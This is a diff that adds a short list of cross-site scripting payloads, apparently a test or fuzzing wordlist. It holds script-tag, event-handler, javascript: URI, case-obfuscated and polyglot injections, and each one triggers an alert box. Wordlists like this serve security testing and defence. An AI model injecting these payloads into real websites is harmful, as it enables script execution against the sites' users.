@@ -1,0 +1,20 @@
+<script>alert(1)</script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+"><svg onload=alert(1)>
+'><svg onload=alert(1)>
+javascript:alert(1)
+<body onload=alert(1)>
+'"--></style></script><script>alert(1)</script>
+<iframe src="javascript:alert(1)">
+<a href="javascript:alert(1)">x</a>
+<ScRiPt>alert(1)</sCriPt>
+<script>alert(String.fromCharCode(88,83,83))</script>
+"-alert(1)-"
+'-alert(1)-'
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */onerror=alert(1) )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert(1)//>\x3e
+'"><img src=x onerror=alert(1)>
